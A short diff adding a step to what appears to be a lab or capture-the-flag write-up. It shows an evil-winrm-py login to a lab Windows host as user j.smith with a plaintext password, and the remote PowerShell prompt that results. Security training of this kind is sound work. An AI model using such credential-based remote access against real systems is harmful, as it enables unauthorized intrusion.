@@ -105,6 +105,20 @@ This user can winrm
 
 # WINRM access as `j.smith` on the windows server
 
+```python
+❯❯❯ python3 venv/bin/evil-winrm-py -i ws.lab -u j.smith -p 'HackSmarter123'
+          _ _            _                             
+  _____ _(_| |_____ __ _(_)_ _  _ _ _ __ ___ _ __ _  _ 
+ / -_\ V | | |___\ V  V | | ' \| '_| '  |___| '_ | || |
+ \___|\_/|_|_|    \_/\_/|_|_||_|_| |_|_|_|  | .__/\_, |
+                                            |_|   |__/  v1.7.0
+
+[*] Connecting to 'ws.lab:5985' as 'j.smith'
+evil-winrm-py PS C:\Users\j.smith\Documents>
+```
+
+I now have access as this user
+
 
 
 
